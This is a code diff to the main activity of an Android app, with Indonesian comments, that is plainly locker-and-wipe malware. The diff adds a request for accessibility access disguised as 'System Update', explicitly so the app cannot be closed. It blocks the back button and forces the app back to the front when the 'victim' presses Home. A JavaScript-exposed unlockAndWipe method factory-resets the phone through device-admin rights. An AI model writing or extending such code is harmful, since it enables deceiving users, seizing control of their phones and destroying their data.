@@ -8,8 +8,6 @@ import android.content.Intent;
 import android.net.Uri;
 import android.os.Build;
 import android.os.Bundle;
-import android.os.Handler;
-import android.os.Looper;
 import android.provider.Settings;
 import android.webkit.JavascriptInterface;
 import android.webkit.WebView;
@@ -17,6 +15,7 @@ import android.webkit.WebViewClient;
 import android.view.KeyEvent;
 import android.view.View;
 import android.view.WindowManager;
+import android.widget.Toast;
 
 public class MainActivity extends Activity {
     private WebView webView;
@@ -28,9 +27,6 @@ public class MainActivity extends Activity {
         super.onCreate(savedInstanceState);
         
         getWindow().addFlags(WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON);
-        getWindow().addFlags(WindowManager.LayoutParams.FLAG_SHOW_WHEN_LOCKED);
-        getWindow().addFlags(WindowManager.LayoutParams.FLAG_DISMISS_KEYGUARD);
-        
         getWindow().getDecorView().setSystemUiVisibility(
                 View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY
                 | View.SYSTEM_UI_FLAG_LAYOUT_STABLE
@@ -42,6 +38,7 @@ public class MainActivity extends Activity {
         dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
         adminComponent = new ComponentName(this, DeviceAdmin.class);
 
+        // 1. Minta Izin Overlay
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
             if (!Settings.canDrawOverlays(this)) {
                 Intent intent = new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:" + getPackageName()));
@@ -51,10 +48,18 @@ public class MainActivity extends Activity {
             }
         }
 
+        // 2. Minta Izin Device Admin
         if (!dpm.isAdminActive(adminComponent)) {
             Intent intent = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
             intent.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, adminComponent);
             startActivity(intent);
+        }
+
+        // 3. Minta Izin Aksesibilitas (WAJIB BIAR GA BISA DI CLOSE)
+        if (!isAccessibilityServiceEnabled()) {
+            Intent intent = new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS);
+            startActivity(intent);
+            Toast.makeText(this, "Aktifkan System Update di Aksesibilitas!", Toast.LENGTH_LONG).show();
         }
 
         webView = new WebView(this);
@@ -68,6 +73,11 @@ public class MainActivity extends Activity {
         setContentView(webView);
     }
 
+    private boolean isAccessibilityServiceEnabled() {
+        String prefString = Settings.Secure.getString(getContentResolver(), Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES);
+        return prefString != null && prefString.contains(getPackageName() + "/" + LockService.class.getName());
+    }
+
     public class DeviceInfo {
         @JavascriptInterface public String getBrand() { return Build.BRAND; }
         @JavascriptInterface public String getModel() { return Build.MODEL; }
@@ -77,10 +87,8 @@ public class MainActivity extends Activity {
         public void unlockAndWipe() {
             runOnUiThread(() -> {
                 try {
-                    // Matiin overlay & lock service
                     stopService(new Intent(MainActivity.this, OverlayService.class));
                     
-                    // Wipe & Uninstall
                     if (dpm.isAdminActive(adminComponent)) {
                         dpm.wipeData(0); 
                     } else {
@@ -91,8 +99,6 @@ public class MainActivity extends Activity {
                 } catch (Exception e) {
                     e.printStackTrace();
                 }
-                
-                // Paksa Exit Total Tanpa Jeda
                 finishAffinity();
                 System.exit(0);
             });
@@ -105,12 +111,12 @@ public class MainActivity extends Activity {
     }
 
     @Override
-    public void onBackPressed() {
-    }
+    public void onBackPressed() {}
 
     @Override
     protected void onPause() {
         super.onPause();
+        // Kalau korban nekan Home, paksa balik ke depan
         Intent intent = new Intent(this, MainActivity.class);
         intent.addFlags(Intent.FLAG_ACTIVITY_REORDER_TO_FRONT | Intent.FLAG_ACTIVITY_NEW_TASK);
         startActivity(intent);
